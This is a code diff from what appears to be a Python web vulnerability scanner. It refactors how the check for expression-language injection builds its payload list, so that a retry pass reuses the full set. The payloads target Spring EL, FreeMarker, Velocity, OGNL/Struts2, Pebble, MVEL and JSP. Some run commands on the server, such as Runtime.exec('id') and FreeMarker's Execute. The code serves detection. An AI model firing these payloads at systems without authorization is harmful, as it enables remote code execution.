@@ -14423,37 +14423,48 @@ def verify_generic_expression_language_injection(
     _b = _sec.randbelow(9000) + 1000
     _expected = _a + _b
 
-    # EL payload variants across different frameworks
-    # Base variants from inline payloads
-    _EL_BASE = [
-        "${T(java.lang.Runtime).getRuntime().exec('id')}",
-        "#{T(java.lang.Math).sqrt(1234)}",
-        f"${{1 * {_a} + {_b}}}",
-        f"#{{{_a} + {_b}}}",
-        f"__${{{_a} + {_b}}}__::~{{}}/",
-        f"${{{_a} + {_b}}}",
-        f"<#assign ex='freemarker.template.utility.Execute'?new()>${{ex('{_a}+{_b}')}}",
-        f"#set($x = {_a} + {_b})${{x}}",
-        f"#set($y = {_a})#set($z = {_b})#set($r = $y + $z)${{r}}",
-        f"{_a}+{_b}",
-        # OGNL / Apache Struts2
-        f"%{{{_a}+{_b}}}",
-        f"%{{(#context['com.opensymphony.xwork2.ActionContext.application'])[{_a}+{_b}]}}",
-        f"%{{@java.lang.Math@abs({_a})+@java.lang.Math@abs({_b})}}",
-        # Pebble template engine (Java)
-        f"{{% set x = {_a} + {_b} %}}{{{{ x }}}}",
-        # MVEL expression language
-        f"({_a} + {_b})",
-        # JSP/JSTL expression
-        f"${{param.x + {_b}}}",
-    ]
-    # Extended variants from payload_kb
-    try:
-        from .payload_kb import load_el_injection_payloads as _lel
-        _EL_KB = _lel(_a, _b)
-    except Exception:
-        _EL_KB = []
-    _EL_VARIANTS = list(dict.fromkeys(_EL_BASE + _EL_KB))
+    def _build_el_variants(a: int, b: int) -> list:
+        """EL payload variants across different frameworks, for the given operands.
+
+        Single source of truth so the baseline-retry branch below (which re-rolls `a`/`b`
+        when the expected sum already appears in an uninjected response) rebuilds the SAME
+        full payload set, not a stale hand-copied subset -- a second hardcoded list here
+        previously dropped 6 of the 16 variants (FreeMarker, the two-variable #set, the bare
+        'a+b' literal, both OGNL application-context/Math.abs variants, and the JSP param.x
+        one) on retry, silently halving coverage for any target whose baseline happens to
+        already contain the expected sum.
+        """
+        _base = [
+            "${T(java.lang.Runtime).getRuntime().exec('id')}",
+            "#{T(java.lang.Math).sqrt(1234)}",
+            f"${{1 * {a} + {b}}}",
+            f"#{{{a} + {b}}}",
+            f"__${{{a} + {b}}}__::~{{}}/",
+            f"${{{a} + {b}}}",
+            f"<#assign ex='freemarker.template.utility.Execute'?new()>${{ex('{a}+{b}')}}",
+            f"#set($x = {a} + {b})${{x}}",
+            f"#set($y = {a})#set($z = {b})#set($r = $y + $z)${{r}}",
+            f"{a}+{b}",
+            # OGNL / Apache Struts2
+            f"%{{{a}+{b}}}",
+            f"%{{(#context['com.opensymphony.xwork2.ActionContext.application'])[{a}+{b}]}}",
+            f"%{{@java.lang.Math@abs({a})+@java.lang.Math@abs({b})}}",
+            # Pebble template engine (Java)
+            f"{{% set x = {a} + {b} %}}{{{{ x }}}}",
+            # MVEL expression language
+            f"({a} + {b})",
+            # JSP/JSTL expression
+            f"${{param.x + {b}}}",
+        ]
+        # Extended variants from payload_kb
+        try:
+            from .payload_kb import load_el_injection_payloads as _lel
+            _kb = _lel(a, b)
+        except Exception:
+            _kb = []
+        return list(dict.fromkeys(_base + _kb))
+
+    _EL_VARIANTS = _build_el_variants(_a, _b)
     _pat = re.compile(rf"(?<!\d){_expected}(?!\d)")
 
     lab = None
@@ -14481,25 +14492,10 @@ def verify_generic_expression_language_injection(
                 _b = _sec.randbelow(9000) + 1000
                 _expected = _a + _b
                 _pat = re.compile(rf"(?<!\d){_expected}(?!\d)")
-                # Rebuild payloads with new operands
-                _EL_BASE = [
-                    "${T(java.lang.Runtime).getRuntime().exec('id')}",
-                    "#{T(java.lang.Math).sqrt(1234)}",
-                    f"${{1 * {_a} + {_b}}}",
-                    f"#{{{_a} + {_b}}}",
-                    f"__${{{_a} + {_b}}}__::~{{}}/",
-                    f"${{{_a} + {_b}}}",
-                    f"#set($x = {_a} + {_b})${{x}}",
-                    f"%{{{_a}+{_b}}}",
-                    f"{{% set x = {_a} + {_b} %}}{{{{ x }}}}",
-                    f"({_a} + {_b})",
-                ]
-                try:
-                    from .payload_kb import load_el_injection_payloads as _lel
-                    _EL_KB = _lel(_a, _b)
-                except Exception:
-                    _EL_KB = []
-                _EL_VARIANTS = list(dict.fromkeys(_EL_BASE + _EL_KB))
+                # Rebuild the FULL payload set (same builder as the initial pass) with the
+                # new operands -- see _build_el_variants' docstring for why this must not be
+                # a separately hand-maintained subset.
+                _EL_VARIANTS = _build_el_variants(_a, _b)
                 step(f"baseline ya contiene {_expected} — re-generando operandos ({_retry+1}/3)")
 
             _el_waf = _WafGuard()
